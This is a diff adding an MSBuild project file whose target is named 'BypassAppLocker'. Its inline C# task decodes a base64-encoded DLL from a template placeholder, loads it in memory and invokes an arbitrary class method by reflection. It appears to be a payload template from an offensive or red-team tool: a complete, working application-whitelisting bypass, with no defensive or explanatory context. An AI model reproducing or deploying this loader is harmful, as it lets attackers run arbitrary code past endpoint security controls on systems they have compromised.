@@ -1,0 +1,50 @@
+<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">  <Target Name="BypassAppLocker">
+    <ReflectiveTask />
+  </Target>
+  <UsingTask TaskName="ReflectiveTask" TaskFactory="CodeTaskFactory" AssemblyFile="C:\Windows\Microsoft.Net\Framework\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll" >
+    <Task>
+      <Code Type="Class" Language="cs">
+        <![CDATA[
+            using System;
+            using System.Reflection;
+            using System.Text;
+            using Microsoft.Build.Framework;
+            using Microsoft.Build.Utilities;
+
+            public class ReflectiveTask : Task {
+                public override bool Execute() {
+                    try {
+                        string base64Dll = "{base64_payload}";
+                        byte[] dllBytes = Convert.FromBase64String(base64Dll);
+                        Assembly assembly = Assembly.Load(dllBytes);
+                        Type type = assembly.GetType("{class_name}");
+                        if (type == null) {
+                            Log.LogError("Failed to load the class");
+                            return false;
+                        }                        
+                        object instance = Activator.CreateInstance(type);                        
+                        MethodInfo method = type.GetMethod("{method_name}");                        
+                        if (method == null) {
+                            Log.LogError("Failed to locate the method");
+                            return false;
+                        }
+                        string [] emptyArgs = new string[0];
+                        object[] methodParams = new object[] { emptyArgs };
+                        method.Invoke(instance, methodParams);
+                    }
+                    catch (Exception ex) {
+                        Log.LogError("[!] EXCEPTION TRAPPED DURING DLL REFLECTION:");
+                        Log.LogError("Error Type: " + ex.GetType().ToString());
+                        Log.LogError("Message: " + ex.Message);
+                        if (ex.InnerException != null) {
+                            Log.LogError("Inner Error: " + ex.InnerException.Message);
+                        }
+                    }
+                    return true;
+                }
+            }
+        ]]>
+      </Code>
+    </Task>
+  </UsingTask>
+</Project>
